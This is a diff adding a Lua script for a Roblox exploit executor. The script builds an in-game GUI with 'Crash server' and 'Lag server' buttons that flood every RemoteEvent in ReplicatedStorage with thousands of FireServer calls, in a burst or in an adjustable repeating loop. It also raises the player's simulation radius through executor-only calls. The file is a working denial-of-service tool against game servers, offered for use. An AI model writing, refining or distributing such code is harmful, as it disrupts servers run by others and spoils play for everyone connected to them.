@@ -1,0 +1,180 @@
+local success, err = pcall(function()
+    sethiddenproperty(game.Players.LocalPlayer, "MaximumSimulationRadius", math.huge)
+    sethiddenproperty(game.Players.LocalPlayer, "SimulationRadius", math.huge)
+
+    local StarterGui = game:GetService("StarterGui")
+    local ReplicatedStorage = game:GetService("ReplicatedStorage")
+    local Players = game:GetService("Players")
+
+    local player = Players.LocalPlayer
+    local playerGui = player:WaitForChild("PlayerGui")
+    local allRemoteEvents = {}
+    local powerLoopActive = false
+    local powerLoopCoroutine
+
+    StarterGui:SetCore("SendNotification", { Title = "Checking RemoteEvents..", Text = "looking for remoteevents on Replicatedstorage." })
+    task.wait(1)
+
+    for _, child in ipairs(ReplicatedStorage:GetChildren()) do
+        if child:IsA("RemoteEvent") then table.insert(allRemoteEvents, child) end
+    end
+
+    if #allRemoteEvents > 0 then
+        StarterGui:SetCore("SendNotification", { Title = "RemoteEvents found!", Text = "Remoteevents found successfully.", Duration = 5 })
+
+        local serverButtonGui = Instance.new("ScreenGui", playerGui)
+        serverButtonGui.Name = "ServerButtonGui"
+        serverButtonGui.ResetOnSpawn = false
+        serverButtonGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+        local serverButton = Instance.new("TextButton", serverButtonGui)
+        serverButton.Name = "ServerButton"; serverButton.Text = "lagger"; serverButton.Font = Enum.Font.SourceSansBold
+        serverButton.TextColor3 = Color3.fromRGB(255, 255, 255); serverButton.TextSize = 14
+        serverButton.BackgroundColor3 = Color3.fromRGB(35, 35, 45); serverButton.BorderSizePixel = 0
+        serverButton.Size = UDim2.fromOffset(50, 50); serverButton.Position = UDim2.fromScale(0.5, 0.5)
+        serverButton.AnchorPoint = Vector2.new(0.5, 0.5)
+        Instance.new("UICorner", serverButton).CornerRadius = UDim.new(0, 8)
+        Instance.new("UIStroke", serverButton).Color = Color3.fromRGB(120, 120, 140)
+
+        local mainServerGui = Instance.new("ScreenGui", playerGui)
+        mainServerGui.Name = "MainServerGui"; mainServerGui.Enabled = false; mainServerGui.ResetOnSpawn = false
+        mainServerGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+        local mainFrame = Instance.new("Frame", mainServerGui)
+        mainFrame.Name = "MainFrame"; mainFrame.Size = UDim2.fromOffset(400, 300)
+        mainFrame.Position = UDim2.fromScale(0.5, 0.5); mainFrame.AnchorPoint = Vector2.new(0.5, 0.5)
+        mainFrame.BackgroundColor3 = Color3.fromRGB(45, 45, 55); mainFrame.BorderSizePixel = 0
+        Instance.new("UICorner", mainFrame).CornerRadius = UDim.new(0, 8)
+        Instance.new("UIStroke", mainFrame).Color = Color3.fromRGB(150, 150, 170); mainFrame.ClipsDescendants = true
+
+        local titleBar = Instance.new("TextLabel", mainFrame)
+        titleBar.Name = "TitleBar"; titleBar.Size = UDim2.new(1, 0, 0, 30); titleBar.BackgroundColor3 = Color3.fromRGB(60, 60, 75)
+        titleBar.Font = Enum.Font.SourceSansBold; titleBar.TextColor3 = Color3.fromRGB(255, 255, 255); titleBar.Text = "Server lag GUI"; titleBar.TextSize = 16
+        Instance.new("UICorner", titleBar).CornerRadius = UDim.new(0, 8)
+
+        local mainButtonsFrame = Instance.new("Frame", mainFrame)
+        mainButtonsFrame.Size = UDim2.new(1, 0, 1, -30); mainButtonsFrame.Position = UDim2.new(0, 0, 0, 30)
+        mainButtonsFrame.BackgroundTransparency = 1
+
+        local powerGuiFrame = Instance.new("Frame", mainFrame)
+        powerGuiFrame.Size = UDim2.new(1, 0, 1, -30); powerGuiFrame.Position = UDim2.new(0, 0, 0, 30)
+        powerGuiFrame.BackgroundTransparency = 1
+        powerGuiFrame.Visible = false
+
+        local button1 = Instance.new("TextButton", mainButtonsFrame)
+        button1.Name = "Button1"; button1.Text = "Crash server"; button1.Font = Enum.Font.SourceSans; button1.TextSize = 16
+        button1.TextColor3 = Color3.fromRGB(220, 220, 220); button1.BackgroundColor3 = Color3.fromRGB(80, 80, 95)
+        button1.Size = UDim2.fromOffset(150, 35); button1.Position = UDim2.new(0.5, 0, 0, 50); button1.AnchorPoint = Vector2.new(0.5, 0)
+        Instance.new("UICorner", button1).CornerRadius = UDim.new(0, 6)
+
+        local button2 = Instance.new("TextButton", mainButtonsFrame)
+        button2.Name = "Button2"; button2.Text = "Lag server"; button2.Font = Enum.Font.SourceSans; button2.TextSize = 16
+        button2.TextColor3 = Color3.fromRGB(220, 220, 220); button2.BackgroundColor3 = Color3.fromRGB(80, 80, 95)
+        button2.Size = UDim2.fromOffset(150, 35); button2.Position = UDim2.new(0.5, 0, 0, 100); button2.AnchorPoint = Vector2.new(0.5, 0)
+        Instance.new("UICorner", button2).CornerRadius = UDim.new(0, 6)
+        
+        local powerLabel = Instance.new("TextLabel", powerGuiFrame)
+        powerLabel.Text = "Power: (20-500)"; powerLabel.Font = Enum.Font.SourceSans; powerLabel.TextSize = 16
+        powerLabel.TextColor3 = Color3.fromRGB(220, 220, 220); powerLabel.BackgroundTransparency = 1
+        powerLabel.Size = UDim2.fromOffset(200, 30); powerLabel.Position = UDim2.new(0.5, 0, 0, 50); powerLabel.AnchorPoint = Vector2.new(0.5, 0)
+
+        local numberBox = Instance.new("TextBox", powerGuiFrame)
+        numberBox.PlaceholderText = "..."; numberBox.Font = Enum.Font.SourceSansBold; numberBox.TextSize = 16
+        numberBox.TextColor3 = Color3.fromRGB(255, 255, 255); numberBox.BackgroundColor3 = Color3.fromRGB(30, 30, 40)
+        numberBox.Size = UDim2.fromOffset(200, 40); numberBox.Position = UDim2.new(0.5, 0, 0, 80); numberBox.AnchorPoint = Vector2.new(0.5, 0)
+        Instance.new("UICorner", numberBox).CornerRadius = UDim.new(0, 6)
+
+        local applyButton = Instance.new("TextButton", powerGuiFrame)
+        applyButton.Text = "Lag"; applyButton.Font = Enum.Font.SourceSansBold; applyButton.TextSize = 18
+        applyButton.TextColor3 = Color3.fromRGB(255, 255, 255); applyButton.BackgroundColor3 = Color3.fromRGB(80, 160, 100)
+        applyButton.Size = UDim2.fromOffset(200, 40); applyButton.Position = UDim2.new(0.5, 0, 0, 140); applyButton.AnchorPoint = Vector2.new(0.5, 0)
+        Instance.new("UICorner", applyButton).CornerRadius = UDim.new(0, 6)
+        
+        local closeButtonX = Instance.new("TextButton", powerGuiFrame)
+        closeButtonX.Text = "X"; closeButtonX.Font = Enum.Font.SourceSansBold; closeButtonX.TextSize = 18
+        closeButtonX.TextColor3 = Color3.fromRGB(220, 220, 220); closeButtonX.BackgroundColor3 = Color3.fromRGB(180, 60, 60)
+        closeButtonX.Size = UDim2.fromOffset(25, 25); closeButtonX.Position = UDim2.new(1, -5, 0, -25); closeButtonX.AnchorPoint = Vector2.new(1, 0)
+        Instance.new("UICorner", closeButtonX).CornerRadius = UDim.new(1, 0)
+        
+        local function resetButton2Appearance()
+            button2.Text = "Lag server"
+            button2.BackgroundColor3 = Color3.fromRGB(80, 80, 95)
+        end
+
+        button1.MouseButton1Click:Connect(function()
+            mainServerGui.Enabled = false
+            StarterGui:SetCore("SendNotification", { Title = "Crashing server..", Text = "server is gonna crash in a few secs", Duration = 3 })
+            task.delay(1, function()
+                if not serverButtonGui.Parent then return end
+                for i = 1, 25000 do for _, r in ipairs(allRemoteEvents) do pcall(function() r:FireServer(i) end) end end
+            end)
+        end)
+        
+        button2.MouseButton1Click:Connect(function()
+            if powerLoopActive then
+                powerLoopActive = false
+                if powerLoopCoroutine then task.cancel(powerLoopCoroutine) end
+                resetButton2Appearance()
+                StarterGui:SetCore("SendNotification", { Title = "Lag stopped", Text = "server lag successfully stopped.", Duration = 4 })
+            else
+                titleBar.Text = "insert the lag power"
+                mainButtonsFrame.Visible = false
+                powerGuiFrame.Visible = true
+            end
+        end)
+        
+        closeButtonX.MouseButton1Click:Connect(function()
+            titleBar.Text = "Server lag GUI"
+            powerGuiFrame.Visible = false
+            mainButtonsFrame.Visible = true
+        end)
+
+        applyButton.MouseButton1Click:Connect(function()
+            local num = tonumber(numberBox.Text)
+            if num and num >= 20 and num <= 500 then -- <-- CHANGED
+                powerLoopActive = true
+                mainServerGui.Enabled = false
+                
+                button2.Text = "stop lag"
+                button2.BackgroundColor3 = Color3.fromRGB(180, 60, 60)
+
+                titleBar.Text = "Server lag GUI"
+                powerGuiFrame.Visible = false
+                mainButtonsFrame.Visible = true
+                
+                powerLoopCoroutine = task.spawn(function()
+                    while powerLoopActive and mainServerGui.Parent do
+                        for i = 1, num do for _, r in ipairs(allRemoteEvents) do pcall(function() r:FireServer(i) end) end end
+                        task.wait(1)
+                    end
+                    powerLoopActive = false
+                    if button2.Parent then resetButton2Appearance() end
+                end)
+            else
+                StarterGui:SetCore("SendNotification", { Title = "Error", Text = "Please insert a number between 20 and 500.", Duration = 4 }) -- <-- CHANGED
+            end
+        end)
+
+        local clickCount, lastClickTime, CLICK_INTERVAL, tipShown = 0, 0, 1, false
+        serverButton.MouseButton1Click:Connect(function()
+            local now = tick(); if now - lastClickTime > CLICK_INTERVAL then clickCount = 1 else clickCount += 1 end; lastClickTime = now
+            if clickCount >= 3 then
+                print("Script has been interrupted.")
+                powerLoopActive = false; if powerLoopCoroutine then task.cancel(powerLoopCoroutine) end
+                StarterGui:SetCore("SendNotification", { Title = "button deleted", Text = "if you want the button back, re-execute this script.", Duration = 5 })
+                mainServerGui:Destroy(); serverButtonGui:Destroy()
+                return
+            end
+            mainServerGui.Enabled = not mainServerGui.Enabled
+            if mainServerGui.Enabled and not tipShown then tipShown=true; StarterGui:SetCore("SendNotification",{Title="tip",Text="tap on the button 3 times to delete it",Duration=5}) end
+        end)
+        local dragging, dragStart, startPos
+        serverButton.InputBegan:Connect(function(i) if i.UserInputType==Enum.UserInputType.MouseButton1 or i.UserInputType==Enum.UserInputType.Touch then dragging,dragStart,startPos=true,i.Position,serverButton.Position; i.Changed:Connect(function() if i.UserInputState==Enum.UserInputState.End then dragging=false end end) end end)
+        serverButton.InputChanged:Connect(function(i) if (i.UserInputType==Enum.UserInputType.MouseMovement or i.UserInputType==Enum.UserInputType.Touch) and dragging then local d=i.Position-dragStart; serverButton.Position=UDim2.new(startPos.X.Scale, startPos.X.Offset+d.X, startPos.Y.Scale, startPos.Y.Offset+d.Y) end end)
+        serverButton.InputEnded:Connect(function(i) if i.UserInputType==Enum.UserInputType.MouseButton1 or i.UserInputType==Enum.UserInputType.Touch then dragging=false end end)
+
+    else
+        StarterGui:SetCore("SendNotification", { Title = "Game not supported", Text = "no remotes were detected on this game, please try a different one.", Duration = 5 })
+    end
+end)
+if not success then warn("Script failed to execute:", err) end
